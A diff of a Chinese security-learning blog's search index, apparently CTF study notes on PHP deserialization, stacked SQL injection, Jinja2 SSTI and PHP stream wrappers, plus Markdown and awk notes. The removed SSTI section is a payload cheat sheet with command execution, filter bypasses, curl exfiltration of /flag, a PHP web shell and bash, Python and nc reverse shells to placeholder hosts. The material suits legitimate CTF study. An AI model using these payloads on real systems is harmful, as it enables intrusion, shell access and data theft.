-POST: func=unserialize&amp;p=O:4:&quot;Test&quot;:2:&#123;s:4:&quot;func&quot;;s:6:&quot;system&quot;;s:1:&quot;p&quot;;s:2:&quot;ls&quot;;&#125;
-
-成功执行！目录下存在index.php和bg.jpg文件
-第2步：查找flag文件使用 find 命令搜索 flag 文件：
-POST: func=unserialize&amp;p=O:4:&quot;Test&quot;:2:&#123;s:4:&quot;func&quot;;s:6:&quot;system&quot;;s:1:&quot;p&quot;;s:18:&quot;find / -name flag*&quot;;&#125;
+四.Markdown的强调语法粗体
 
 
-找到flag路径为 /tmp/flagoefiu4r93。
-第3步：读取flagPOST: func=unserialize&amp;p=O:4:&quot;Test&quot;:2:&#123;s:4:&quot;func&quot;;s:6:&quot;system&quot;;s:1:&quot;p&quot;;s:22:&quot;cat /tmp/flagoefiu4r93&quot;;&#125;
-成功找到flag
+语法
+文本
+预览
+
+
+
+**  **
+**粗体**字符
+粗体字符
+
+
+__  __（不建议）
+__粗体__字符
+粗体字符
+
+
+斜体
+
+
+语法
+文本
+预览
+
+
+
+*  *
+*斜体*字符
+斜体字符
+
+
+_  _（不建议）
+_斜体_字符
+斜体字符
+
+
+粗体加斜体
+
+
+语法
+文本
+预览
+
+
+
+***  ***
+***粗斜***字符
+粗斜字符
+
+
+___  ___
+___粗斜___字符
+粗斜字符
+
+
+五.Markdown引用语法要创建块引用，请在段落前添加一个 &gt; 符号。
+这是一个块引用
+块引用可以包含多个段落，每个段落前都需要添加 &gt; 符号。
+
+嵌套块引用
+这是一个块引用
+
+这是一个嵌套的块引用
+
+这是一个更深层的嵌套块引用
+
+
+
+六.Markdown列表语法无序列表要创建无序列表，请在每个列表项前添加破折号 (-)、星号 (*) 或加号 (+) 。
+
+
+列表项 1
+列表项 2
+列表项 3
+
+
+有序列表要创建有序列表，请在每个列表项前添加数字和一个英文句点。
+
+第一个列表项
+第二个列表项
+第三个列表项
+
+
+嵌套列表
+
+第一个列表项
+嵌套的无序列表项
+嵌套的无序列表项
+
+
+第二个列表项
+嵌套的有序列表项
+嵌套的有序列表项
+
+
+
+
+七.Markdown代码语法行内代码要将单词或短语表示为代码，请将其包裹在反引号 (`) 中。
+
+这是 行内代码 示例
+代码块要创建代码块，请将代码块的每一行都缩进至少四个空格或一个制表符。
+function hello() &#123;    console.log(&quot;Hello, Markdown!&quot;);&#125;
+
+或者可以使用三个反引号 (```) 来创建代码块，这是更常用的方法：
+function hello() &#123;    console.log(&quot;Hello, Markdown!&quot;);&#125;
+
+八.Markdown分隔线语法要创建分隔线，请在单独一行上使用三个或更多的星号 (***)、破折号 (---) 或下划线 (___) ，并且不能包含其他内容。
+
+
+
+
+
+九.Markdown链接语法基本链接要创建链接，请使用方括号 [] 包裹链接文本，后面跟着圆括号 () 包裹链接地址。
+[文本](网址)
+百度
+
+带标题的链接还可以在链接地址后面添加可选的标题，用引号包裹。
+[文本](网址 “标题”)
+百度
+
+引用样式链接引用样式链接由两部分组成：
+&gt;[文本1](网址1 “标题1”)&gt;[文本2](网址2 “标题2”)
+百度Google
+
+十.Markdown图片语法基本图片要添加图片，请使用感叹号 (!)，后跟方括号 [] 包裹替代文本，然后是圆括号 () 包裹图片链接。
+![示例图片](图片地址)
+带标题的图片您还可以在图片链接后面添加可选的标题，用引号包裹。
+
+![示例图片](图片地址 “图片标题”)
+引用样式图片与链接类似，图片也可以使用引用样式：
+
+![示例图片](图片地址 “图片标题”)
+十一.Markdown转义字符语法要显示原本用于格式化 Markdown 文档的特殊字符，请在字符前添加反斜杠 (\)。
+* 这不是斜体文本 *# 这不是标题[ 这不是链接开始
 ]]></content>
       <tags>
-        <tag>反序列化</tag>
-        <tag>命令执行</tag>
+        <tag>markdown</tag>
       </tags>
   </entry>
   <entry>
-    <title>[强网杯 2019]随便注(堆叠注入+PREPARE/EXECUTE+CONCAT拼接字符串 绕过)</title>
-    <url>/2026/06/03/%5B%E5%BC%BA%E7%BD%91%E6%9D%AF%202019%5D%E9%9A%8F%E4%BE%BF%E6%B3%A8(%E5%A0%86%E5%8F%A0%E6%B3%A8%E5%85%A5+PREPARE-EXECUTE+CONCAT%E6%8B%BC%E6%8E%A5%E5%AD%97%E7%AC%A6%E4%B8%B2%20%E7%BB%95%E8%BF%87)/</url>
-    <content><![CDATA[题目描述查看题目页面源码
-信息收集测试基本注入输入 1，返回正常查询结果：
-array(2) &#123;  [0]=&gt; string(1) &quot;1&quot;  [1]=&gt; string(7) &quot;hahahah&quot;&#125;
+    <title>php伪协议</title>
+    <url>/2026/05/05/php%E4%BC%AA%E5%8D%8F%E8%AE%AE/</url>
+    <content><![CDATA[php伪协议的作用
+PHP 内置了多种 流封装器（Stream Wrappers），用于处理不同的输入&#x2F;输出方式。它们像“协议”一样，允许你用 协议名:&#x2F;&#x2F; 的格式访问各种数据源。
 
-说明查询返回两列数据。
-尝试闭合输入 1&#39; 产生报错：
-
-确认是 MariaDB，单引号字符型注入。尝试闭合：
-1&#x27;#
-
-成功返回正常结果。
-发现 WAF 过滤尝试 UNION SELECT 时发现存在关键词过滤：
-
-过滤了：select、update、delete、drop、insert、where 以及 .（点号），大小写不敏感。
-这就意味着常规的联合查询注入（UNION SELECT）无法直接使用。
-尝试绕过 SELECT 过滤注释绕过1&#x27; union SEL/**/ECT 1,2#
-
-结果：语法错误，MariaDB 不识别 SEL/**/ECT。
-双 URL 编码1&#x27; union %2553%2545%254c... 
-
-结果：PHP 只解码一次，SQL 层面收到的是 %53%45... 字符串，未执行。
-数组绕过?inject[]=1&#x27; union select 1,2#
-
-结果：preg_match() 收到数组返回 false 绕过了过滤，但 SQL 查询也因数组参数报错。
-堆叠注入既然 UNION SELECT 走不通，试试堆叠注入（Stacked Injection）——PHP 可能使用了 mysqli_multi_query() 来支持多条 SQL 语句执行。
-查看表名
-成功！页面输出：有两张表：words 和 1919810931114514（纯数字表名）。
-查看表结构查看 words 表：
-1&#x27;;desc words#
-
-查看 1919810931114514 表（数字表名需用反引号包裹）：
-
-关键发现：1919810931114514 表中有一个 flag 字段！
-读取 flag绕过 SELECT 的最终方案select 被过滤，但我们可以在堆叠注入中用字符串拼接+预编译执行绕过：
-1&#x27;;SET @sql=concat(&#x27;SE&#x27;,&#x27;LECT flag FROM `1919810931114514`&#x27;);PREPARE s FROM @sql;EXECUTE s;#
+常见的php伪协议
 
 
-原理
-concat(&#39;SE&#39;,&#39;LECT ...&#39;) — 将关键词 SELECT 拆成 &#39;SE&#39; 和 &#39;LECT...&#39; 两部分拼接，绕过 preg_match 对 select 的检测
-PREPARE s FROM @sql — 将拼接好的 SQL 字符串预编译为一个语句
-EXECUTE s — 执行预编译语句，等同于执行 SELECT flag FROM \1919810931114514`&#96;
-反引号包裹表名 — 纯数字表名必须用反引号引用，否则 MariaDB 会解析为数字常量
-
-拿到 Flag
-Flag: DASCTF{cda20879-8082-4d93-a8a0-f959f5a93373} ✅
-知识点总结
-
-
-技术
-说明
+伪协议
+作用
 
 
 
-堆叠注入
-利用 mysqli_multi_query() 执行多条 SQL 语句，用 ; 分隔
+file://
+访问本地文件系统（默认）
 
 
-PREPARE&#x2F;EXECUTE
-MySQL&#x2F;MariaDB 的预编译执行机制，可动态执行拼接的 SQL
+http:// &#x2F; https://
+访问 HTTP 网络资源
 
 
-CONCAT 字符串拼接
-拆分敏感关键词绕过正则过滤
+php://input
+读取原始 POST 数据（常用于 getshell）
 
 
-DESC 查看表结构
-替代 SHOW COLUMNS FROM，同样可查看字段信息
+php://filter
+对本地文件进行读&#x2F;写时应用过滤器
 
 
-反引号包裹
-纯数字表名、特殊字符表名需用反引号转义
+php://stdin &#x2F; php://stdout
+标准输入&#x2F;输出流
 
+
+data://
+将 base64 或纯文本当作文件处理
+
+
+zip:// &#x2F; phar://
+访问压缩包内的文件
+
+
+?file&#x3D;php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode&#x2F;resource&#x3D;index.php的结构php://filter/convert.base64-encode/resource=index.php│            │                       │└─主协议     └─过滤器                 └─目标资源（要读取的文件）
+
+php:&#x2F;&#x2F;filter：固定协议头。
+
+convert.base64-encode：过滤器，告诉 PHP 在读取文件内容后，对数据进行 base64_encode() 编码。
+
+resource&#x3D;index.php：目标文件，即要读取的原始文件路径。
+
+
+base64 编码的作用
+如果不加过滤器，当 include 或 require 包含一个 PHP 文件时，PHP 会 直接执行该文件中的 PHP 代码，而不是返回源代码。例如 include(‘index.php’) 会运行 index.php 里的逻辑，无法看到其中的 PHP 标签内的内容。而 php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode 会把 文件原始内容（包括  标签）视为字符串，进行 base64 编码后再交给 include。由于 base64 编码后的内容不包含 &lt;?php 标签，PHP 不会执行它，只会输出编码后的字符串。收到该字符串后手动解码，就可以得到完整的源码。
+
+使用场景
+本地文件包含（LFI）漏洞的利用
+
+
+目标存在 include($_GET[‘page’]) 或 file_get_contents($_GET[‘file’]) 等函数。
+
+想读取源码（而不是执行），就用 php:&#x2F;&#x2F;filter。
+
+如果想执行任意 PHP 代码，可以用 php:&#x2F;&#x2F;input、data:&#x2F;&#x2F;、phar:&#x2F;&#x2F; 等。
+
+
+
+绕过文件扩展名限制
+
+
+有些程序会自动拼接后缀（如 .php），php:&#x2F;&#x2F;filter 不受后缀影响（因为过滤器本身不依赖扩展名）。
+
+例如：?file&#x3D;php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode&#x2F;resource&#x3D;..&#x2F;..&#x2F;..&#x2F;etc&#x2F;passwd 可以直接读取 &#x2F;etc&#x2F;passwd。
+
+
+
+多过滤器链式处理
+
+
+可以叠加多个过滤器，例如：php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode|convert.base64-decode&#x2F;resource&#x3D;index.php（先编码再解码，最后得到原始内容，有时用于绕过 WAF）
 
 ]]></content>
       <tags>
-        <tag>解题wp</tag>
-        <tag>sql注入</tag>
-        <tag>堆叠注入</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>SSTI漏洞</title>
-    <url>/2026/05/24/SSTI%E6%BC%8F%E6%B4%9E/</url>
-    <content><![CDATA[常用注入模块
-查找所需模块对应位置（编号）
-构造payload
-
-1. 文件读取&#123;&#123;&quot;&quot;.__class__.__mro__[1].__subclasses__()[79][&quot;get_data&quot;](0,&quot;/etc/passwd&quot;)&#125;&#125;
-2. 内建函数eval&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[65].__init__.__globals__[&quot;__builtins__&quot;][&quot;eval&quot;](&quot;__import__(&#x27;os&#x27;).popen(&#x27;cat /etc/passwd&#x27;).read()&quot;)&#125;&#125;
-3. os模块&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[199].__init__.__globals__[&#x27;os&#x27;].popen(&quot;ls -l /opt&quot;).read()&#125;&#125;
-4. importlib类&#123;&#123;[].__class__.__base__.__subclasses__()[69][&quot;load_module&quot;](&quot;os&quot;)[&quot;popen&quot;](&quot;ls -l /opt&quot;).read()&#125;&#125;
-5. linecache函数&#123;&#123;[].__class__.__base__.__subclasses__()[191].__init__.__globals__[&#x27;linecache&#x27;][&#x27;os&#x27;].popen(&#x27;ls -l /&#x27;).read()&#125;&#125;
-6. subprocess.Popen类&#123;&#123;[].__class__.__base__.__subclasses__()[200](&quot;ls /&quot;,shell=True,stdout=-1).communicate()[0].strip()&#125;&#125;
-
-7.利用Flask的配置对象 config&#123;&#123;config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;whoami&#x27;).read()&#125;&#125;
-
-8.利用Flask的url_for函数&#123;&#123;url_for.__globals__.os.popen(&#x27;whoami&#x27;).read()&#125;&#125;
-9. 利用lipsum模块读取文件lipsum.__globals__.__builtins__.__import__(&#x27;os&#x27;).popen(&#x27;ls&#x27;).read()
-SSTI绕过技巧1. 绕过过滤双大括号当服务器过滤了 &#123;&#123;` 和 `&#125;&#125; 时，可以使用 Jinja2 的 &#123;% ... %&#125; 语句块配合 print 来执行：
-&#123;&#123;print(&quot;&quot;.__class__.__mro__[1].__subclasses__()[79].get_data(0,&quot;/etc/passwd&quot;))&#125;&#125;
-
-若 print 也被过滤，可利用 if 判断做盲注：
-&#123;&#123;if &quot;&quot;.__class__.__mro__[1].__subclasses__()[79].get_data(0,&quot;/etc/passwd&quot;)%&#125;yes&#123;&#123;endif&#125;&#125;
-
-2. 无回显SSTI（Blind SSTI）当执行结果不直接回显到页面时，需要通过带外方式（OOB）获取数据：
-DNSlog &#x2F; HTTP外带：
-&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[199].__init__.__globals__[&#x27;os&#x27;].popen(&#x27;curl http://your-server/$(cat /flag)&#x27;).read()&#125;&#125;
-
-写入Web目录：
-&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[199].__init__.__globals__[&#x27;os&#x27;].popen(&#x27;echo &lt;?php system($_GET[1]);?&gt; &gt; /var/www/html/shell.php&#x27;).read()&#125;&#125;
-
-时间盲注检测：
-&#123;&#123;if &quot;&quot;.__class__.__mro__[2].__subclasses__()[79].get_data(0,&quot;/etc/passwd&quot;).startswith(&quot;root&quot;)%&#125;&#125;&#123;&#123;print(&quot;found&quot;)&#125;&#125;&#123;&#123;endif&#125;&#125;
-
-反弹Shell：
-# 攻击机监听：nc -lvnp 4444# SSTI payload - 方法一：bash反弹&#123;&#123;config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;bash -c &quot;bash -i &gt;&amp; /dev/tcp/your-ip/4444 0&gt;&amp;1&quot;&#x27;).read()&#125;&#125;# 方法二：Python反弹&#123;&#123;config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;python3 -c &quot;import os,socket,subprocess;s=socket.socket();s.connect((\&quot;your-ip\&quot;,4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\&quot;/bin/sh\&quot;,\&quot;-i\&quot;])&quot;&#x27;).read()&#125;&#125;# 方法三：nc反弹&#123;&#123;config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;nc 攻击机ip 4444 -e /bin/sh&#x27;).read()&#125;&#125;
-
-3. getitem绕过中括号过滤当 [] 被过滤时，使用 __getitem__() 方法替代：
-&#123;&#123;&quot;&quot;.__class__.__mro__.__getitem__(1).__subclasses__().__getitem__(79)&#125;&#125;
-
-&#123;&#123;&quot;&quot;.__class__.__bases__.__getitem__(0).__subclasses__().__getitem__(199).__init__.__globals__.__getitem__(&quot;os&quot;).popen.__getitem__(&quot;read&quot;)&#125;&#125;
-
-4. request请求绕过单双引号过滤当引号被过滤时，通过 request 对象从外部传入参数：
-GET参数传递：
-&#123;&#123;&quot;&quot;.__class__.__bases__.__getitem__(0).__subclasses__().__getitem__(199).__init__.__globals__.__getitem__(request.args.p).popen(request.args.cmd).read()&#125;&#125;# URL: ?p=os&amp;cmd=whoami
-
-Cookie传递（适合参数被记录的情况）：
-&#123;&#123;&quot;&quot;.__class__.__bases__.__getitem__(0).__subclasses__().__getitem__(199).__init__.__globals__.__getitem__(request.cookies.p).popen(request.cookies.cmd).read()&#125;&#125;
-
-request.values传多参数：
-&#123;&#123;&quot;&quot;.__class__.__bases__.__getitem__(0).__subclasses__().__getitem__(199).__init__.__globals__.__getitem__(request.values.a).popen(request.values.b).read()&#125;&#125;
-
-5. 过滤器绕过下划线过滤当 _ 被过滤时，利用 attr() 过滤器配合十六进制编码绕过：
-&#123;&#123;&quot;&quot;|attr(&quot;\x5f\x5fclass\x5f\x5f&quot;)|attr(&quot;\x5f\x5fbases\x5f\x5f&quot;)|attr(&quot;\x5f\x5fgetitem\x5f\x5f&quot;)(0)&#125;&#125;
-
-其中 \x5f 是下划线 _ 的十六进制编码。
-也可结合 request 传入属性名：
-&#123;&#123;&quot;&quot;|attr(request.args.a)&#125;&#125;# URL: ?a=__class__
-
-6. 中括号绕过点过滤当 . 被过滤时，完全使用 [] 加字符串来访问属性和方法：
-&#123;&#123;&quot;&quot;[&quot;__class__&quot;][&quot;__bases__&quot;][0][&quot;__subclasses__&quot;]()&#125;&#125;
-
-&#123;&#123;&quot;&quot;[&quot;__class__&quot;][&quot;__mro__&quot;][1][&quot;__subclasses__&quot;]()[199][&quot;__init__&quot;][&quot;__globals__&quot;][&quot;os&quot;][&quot;popen&quot;](&quot;whoami&quot;)[&quot;read&quot;]()&#125;&#125;
-
-7. 绕过关键字过滤当特定关键字（如 class、base、mro 等）被过滤时，使用字符串拼接：
-&#123;&#123;&quot;&quot;|attr(&quot;__cla&quot;+&quot;ss__&quot;)|attr(&quot;__ba&quot;+&quot;ses__&quot;)[0]&#125;&#125;
-
-十六进制编码：
-&#123;&#123;&quot;&quot;|attr(&quot;\x5f\x5f\x63\x6c\x61\x73\x73\x5f\x5f&quot;)&#125;&#125;
-
-base64编码配合eval：
-&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[65].__init__.__globals__[&quot;__builtins__&quot;][&quot;eval&quot;](&quot;__import__(&#x27;os&#x27;).popen(&#x27;whoami&#x27;).read()&quot;)&#125;&#125;
-
-Jinja2 字符串拼接操作符：利用 Jinja2 特有的 ~ 符号进行字符串拼接：
-&#123;%set a=&quot;__cla&quot;%&#125;&#123;%set b=&quot;ss__&quot;%&#125;&#123;&#123;a~b&#125;&#125;
-完整示例：
-&#123;%set a=&quot;__cla&quot;%&#125;&#123;%set b=&quot;ss__&quot;%&#125;&#123;&#123;&quot;&quot;|attr(a~b)|attr(&quot;__bases__&quot;)[0]&#125;&#125;
-
-使用过滤器变形还原：利用模板引擎内置的过滤器将字符串变形后再恢复：
-# reverse 过滤器反转字符串&#123;%set a=&quot;__ssalc__&quot;|reverse%&#125;&#123;&#123;a&#125;&#125;  # __ssalc__ 是 __class__ 的反写 &#123;%set a=&quot;__claee__&quot;|replace(&quot;ee&quot;,&quot;ss&quot;)%&#125;&#123;&#123;a&#125;&#125;  # __class__ 是 __claee__ 的变形# 完整利用示例&#123;%set cls=&quot;__ssalc__&quot;|reverse%&#125;&#123;&#123;&quot;&quot;|attr(cls)|attr(&quot;__bases__&quot;)&#125;&#125;&#123;%set a=&quot;__claee__&quot;|replace(&quot;ee&quot;,&quot;ss&quot;)%&#125;&#123;&#123;&quot;&quot;|attr(a)|attr(&quot;__bases__&quot;)&#125;&#125;
-利用 Python 内置 chr() 函数：通过 chr() 函数用 ASCII 码生成字符：
-# 获取 chr 函数&#123;%set chr=url_for.__globals__[&#x27;__builtins__&#x27;].chr%&#125;&#123;&#123;&quot;&quot;[chr(95)%2bchr(95)%2bchr(99)%2bchr(108)%2bchr(97)%2bchr(115)%2bchr(115)%2bchr(95)%2bchr(95)]&#125;&#125;
-
-8. Length过滤器绕过数字过滤当数字被过滤时，利用 |length 过滤器生成数字：
-# 生成数字 1&#123;%set a=(dict(a=1)|length)%&#125;# 生成数字 2&#123;%set b=(dict(a=1,b=1)|length)%&#125;# 以此类推，通过拼接不同数量的字典键来生成任意数字
-
-利用字符串长度：
-&#123;%set one=(dict(a=1)|length)%&#125;           # 1&#123;%set two=(dict(a=1,b=1)|length)%&#125;        # 2&#123;%set three=(dict(a=1,b=1,c=1)|length)%&#125;  # 3
-
-组合数字：
-&#123;%set one=(dict(a=1)|length)%&#125;&#123;%set zero=(self|length)%&#125;               # 当self长度为0时&#123;%set ten=(one~zero)|int%&#125;               # 字符串拼接后再转int得到10
-9. 获取config文件相关内容除了直接使用 &#123;config&#125;&#125; 外，还有其他方式获取 Flask 配置：
-通过self获取config：
-&#123;&#123;self.__init__.__globals__[&quot;current_app&quot;].config&#125;&#125;
-
-通过get_flashed_messages获取：
-&#123;&#123;get_flashed_messages.__globals__[&quot;current_app&quot;].config&#125;&#125;
-
-通过url_for获取：
-&#123;&#123;url_for.__globals__[&quot;current_app&quot;].config&#125;&#125;
-
-遍历config中的敏感信息：
-&#123;&#123;config.__dict__&#125;&#125;
-
-&#123;%for k,v in config.items()%&#125;&#123;%k&#125;&#125;:&#123;%v&#125;&#123;%endfor%&#125;
-
-通过__init__获取全局变量中的config：
-&#123;&#123;&quot;&quot;.__class__.__bases__[0].__subclasses__()[65].__init__.__globals__[&quot;current_app&quot;].config&#125;&#125;
-10.读取环境变量的方法&#123;&#123;config.__class__.__init__.__globals__[&#x27;os&#x27;].environ&#125;&#125;
-&#123;&#123;cycler.__init__.__globals__.os.environ.FLAG&#125;&#125;
-&#123;&#123;lipsum.__globals__.os.environ.FLAG&#125;&#125;
-&#123;&#123;url_for.__globals__.os.environ.FLAG&#125;&#125;
-&#123;&#123;get_flashed_messages.__globals__.os.environ.FLAG&#125;&#125;
-11关用内置open函数读取文件&#123;%set a=dict(config=1)|join%&#125;&#123;%set b=dict(__class__=1)|join%&#125;&#123;%set c=dict(__init__=1)|join%&#125;&#123;%set d=dict(__globals__=1)|join%&#125;              &#123;%set i=dict(__getitem__=1)|join%&#125;&#123;%set e=dict(__builtins__=1)|join%&#125;&#123;%set f=dict(open=1)|join%&#125;&#123;%set g=dict(flag=1)|join%&#125;&#123;%set h=dict(read=1)|join%&#125;&#123;&#123;config|attr(b)|attr(c)|attr(d)|attr(i)(e)|attr(i)(f)(g)|attr(h)()&#125;&#125;
-构造空格执行cat flag&#123;%set a=dict(config=1)|join%&#125;&#123;%set b=dict(__class__=1)|join%&#125;&#123;%set c=dict(__init__=1)|join%&#125;&#123;%set d=dict(__globals__=1)|join%&#125;&#123;%set i=dict(__getitem__=1)|join%&#125;&#123;%set kg=lipsum|string|attr(i)(9)%&#125;#构造空格&#123;%set l=dict(cat=1)|join%&#125;&#123;%set m=dict(flag=1)|join%&#125;&#123;%set o=l~kg~m%&#125;&#123;%set e=dict(os=1)|join%&#125;&#123;%set f=dict(popen=1)|join%&#125;&#123;%set h=dict(read=1)|join%&#125;&#123;&#123;config|attr(b)|attr(c)|attr(d)|attr(i)(e)|attr(f)(o)|attr(h)()&#125;&#125;
-
-
-
-
-
-
-
-
-]]></content>
-      <tags>
-        <tag>SSTI</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>awk脚本的语法</title>
-    <url>/2026/03/25/awk%E8%84%9A%E6%9C%AC%E7%9A%84%E8%AF%AD%E6%B3%95/</url>
-    <content><![CDATA[如何调用脚本一. 使用 -f 选项运行脚本将 awk 命令写入一个文本文件（例如 my.awk），然后用 -f 调用：awk -f my.awk 输入文件1 [输入文件2 ...]
-示例脚本 my.awk:BEGIN &#123; print &quot;开始处理&quot; &#125;&#123; print &quot;行号:&quot; NR, &quot;内容:&quot; $0 &#125;END &#123; print &quot;处理完成&quot; &#125;
-运行：awk -f my.awk data.txt
-二. 让 awk 脚本直接可执行（shebang）在脚本文件的第一行添加 #!&#x2F;usr&#x2F;bin&#x2F;awk -f，然后赋予执行权限。示例脚本 count.awk：#!/usr/bin/awk -f# 统计非空行数量BEGIN &#123; count = 0 &#125;NF &gt; 0 &#123; count++ &#125;END &#123; print &quot;非空行数:&quot;, count &#125;
-赋予权限并运行：chmod +x count.awk./count.awk data.txt
-注意：shebang 中 awk 的路径是 &#x2F;usr&#x2F;bin&#x2F;awk，也可用 #!&#x2F;usr&#x2F;bin&#x2F;env awk -f 以增强可移植性。三. 在脚本中处理多个文件awk -f script.awk file1.txt file2.txt
-
-四. 向脚本传递变量使用 -v 选项可以在脚本执行前定义变量：awk -f script.awk -v threshold=100 data.txt
-脚本内可直接使用 threshold。五. 结合其他选项
-指定字段分隔符：awk -F, -f script.awk data.csv
-使用多个脚本文件：可以多次使用 -f，如 awk -f common.awk -f main.awk data.txt
-
-六.调试与注意事项
-语法检查：可用 awk -f script.awk –source ‘BEGIN{exit}’ 简单检查，或使用 gawk –lint -f script.awk。
-脚本中的注释：以 # 开头，直到行末。
-换行与分号：语句之间可用分号分隔，也可换行。
-函数定义：支持自定义函数，放在脚本中适当位置。
-
-awk脚本的结构和语法一.脚本的基本结构BEGIN &#123; 初始化操作 &#125;            # 在处理任何输入行之前执行/正则/ &#123; 匹配时执行的动作 &#125;     # 匹配正则的行条件表达式 &#123; 动作 &#125;             # 条件为真时执行END &#123; 汇总操作 &#125;               # 所有输入行处理完后执行
-示例：BEGIN &#123; FS=&quot;:&quot;; print &quot;开始处理&quot; &#125;$3 &gt;= 1000 &#123; print $1, $3 &#125;END &#123; print &quot;处理完成&quot; &#125;
-二.变量与内置变量内置变量（部分）
-
-
-变量
-含义
-
-
-
-$0
-当前整行
-
-
-$n
-第n个字段
-
-
-NF
-当前行字段数
-
-
-NR
-当前行号（所有文件累计）
-
-
-FNR
-当前文件内行号
-
-
-FS
-输入字段分隔符（默认空格或制表符）
-
-
-OFS
-输出字段分隔符（默认空格）
-
-
-RS
-输入记录分隔符（默认换行）
-
-
-ORS
-输出记录分隔符（默认换行）
-
-
-ARGC, ARGV
-命令行参数数组
-
-
-FILENAME
-当前输入文件名
-
-
-三.用户自定义变量变量名由字母、数字、下划线组成，区分大小写，无需显式声明，默认值为空字符串或0。BEGIN &#123; count = 0 &#125;&#123; count++ &#125;END &#123; print &quot;总行数:&quot;, count &#125;
-运算符
-算术：+、 -、 *、 &#x2F;、 %、 ^（^ 为乘方）
-
-字符串连接：空格, “a” “b” 得 “ab”
-
-赋值：&#x3D;、 +&#x3D;、 -&#x3D;、 *&#x3D;、 &#x2F;&#x3D;、 %&#x3D;、 ^&#x3D;
-
-比较：&#x3D;&#x3D;、 !&#x3D;、 &gt;、 &lt;、 &gt;&#x3D;、 &lt;&#x3D;（字符串比较按字典序）
-
-逻辑：&amp;&amp;、||、!
-
-三元：条件 ? 表达式1 : 表达式2
-
-
-四.控制语句if-elseif (条件) &#123;    语句&#125; else if (条件) &#123;    语句&#125; else &#123;    语句&#125;
-while&#x2F;do-whilewhile (条件) 语句do 语句 while (条件)
-for循环for (初始化; 条件; 迭代) 语句for (i in 数组) 语句   # 遍历数组下标
-未完待续
-]]></content>
-      <tags>
-        <tag>linux</tag>
+        <tag>php伪协议</tag>
       </tags>
   </entry>
   <entry>
@@ -2907,186 +3175,132 @@ grep 搜索文件内容
       </tags>
   </entry>
   <entry>
-    <title>linux三剑客</title>
-    <url>/2026/03/25/linux%E4%B8%89%E5%89%91%E5%AE%A2/</url>
-    <content><![CDATA[一. grep —— 文本搜索工具作用：根据正则表达式或固定字符串，从文件或标准输入中过滤出匹配的行。基本语法:grep [选项] PATTERN [文件…]常用选项：-i：忽略大小写r：递归搜索目录中的文件-v：反向匹配，显示不包含匹配的行-n：显示匹配行的行号-l：仅列出包含匹配的文件名常用场景：1.搜索日志中的错误信息2.从配置文件中查找特定设置3.结合管道过滤其他命令的输出常见用法：
-grep “error” app.log          # 在文件中搜索包含 error 的行
-grep -i “warning” app.log     # 忽略大小写
-grep -r “TODO” .&#x2F;src          # 递归搜索目录下所有文件
-grep -E “error|fail” log      # 使用扩展正则匹配多个模式
+    <title>sql注入一</title>
+    <url>/2026/04/11/sql%E6%B3%A8%E5%85%A5/</url>
+    <content><![CDATA[一.判断数字型和字符型sql注入
+在表单数据后添加 and 1&#x3D;1&#x2F;1&#x3D;2&#x2F;3-1如果无论1&#x3D;1或1&#x3D;2都能正常登录，说明是字符型sql注入，否则是数字型sql注入。
 
-二. sed —— 流编辑器作用：非交互式地对文本进行增、删、改、查等编辑操作，尤其适合脚本中批量处理文本。基本语法：sed [选项] ‘命令’ 文件常用选项：-e：添加执行的脚本-i：直接修改文件-n：取消默认输出常用命令：s&#x2F;regexp&#x2F;replacement&#x2F;g：替换匹配的文本d：删除匹配的行p：打印匹配的行常用场景：1.替换文件中的文本2.删除空行或指定行3.在指定行前&#x2F;后插入内容在文本中插入或添加内容:1. 在指定行前插入（i）sed &#x27;3 i\这是插入的内容&#x27; file.txt   # 在第3行前插入一行sed &#x27;/pattern/ i\内容&#x27; file.txt     # 在匹配到的行前插入
-2. 在指定行后追加（a）sed &#x27;3 a\这是追加的内容&#x27; file.txt   # 在第3行后追加一行sed &#x27;/pattern/ a\内容&#x27; file.txt     # 在匹配到的行后追加
-3. 在文件末尾追加sed &#x27;$ a\最后一行追加的内容&#x27; file.txt
-4. 在文件开头插入sed &#x27;1 i\第一行插入的内容&#x27; file.txt
-常见用法：
-sed ‘s&#x2F;old&#x2F;new&#x2F;g’ file.txt     # 将所有 old 替换为 new（打印到终端）
-sed -i ‘s&#x2F;old&#x2F;new&#x2F;g’ file.txt  # 直接修改文件（-i 参数）
-sed ‘&#x2F;^$&#x2F;d’ file.txt           # 删除空行
-sed -n ‘5,10p’ file.txt        # 打印第5到10行
+以上两个1&#x3D;1和1&#x3D;2都能正常登录，说明是字符型sql注入二.查找注点
+在字符型注入表单数据前面或后面加上’ ,” ,’) ,”) 查看引号的包裹方式
 
-三. awk —— 文本处理与报告生成工具作用：一种强大的编程语言，擅长按列处理结构化文本，支持条件判断、循环、数组和格式化输出。基本语法：awk ‘脚本’ 文件常用选项：-F：指定字段分隔符常用内置变量：1.NR：记录的行号2.NF：字段的个数3.$0：当前行的全部文本4.$n：第n个字段常用场景：1.提取日志中的特定字段（如 IP、时间）2.对数据进行求和、统计3.将非结构化文本整理成报表常见用法：
-awk ‘{print $1}’ file.txt      # 打印每行的第一列（默认以空格&#x2F;制表符分隔）
-awk ‘$3 &gt; 100 {print $1, $2}’ data.txt    （第三列大于100时打印前两列）
-awk -F’,’ ‘{sum+&#x3D;$2} END {print sum}’ data.csv    （对CSV文件第二列求和）
-awk ‘&#x2F;example&#x2F; {print NR, $0}’ filename.txt（打印包含”example”的行的行号和内容）
+三.判断查询的列数
+因为union合并的两个查询语句列数必须相同，所以必须查询系统表的列数，然后使注入的sql语句列数与系统表的列数相同。先从大到小以二分法试，直到试对。
+查询的函数为group by h和 order by (推荐用group by,更不容易被防火墙拦截)
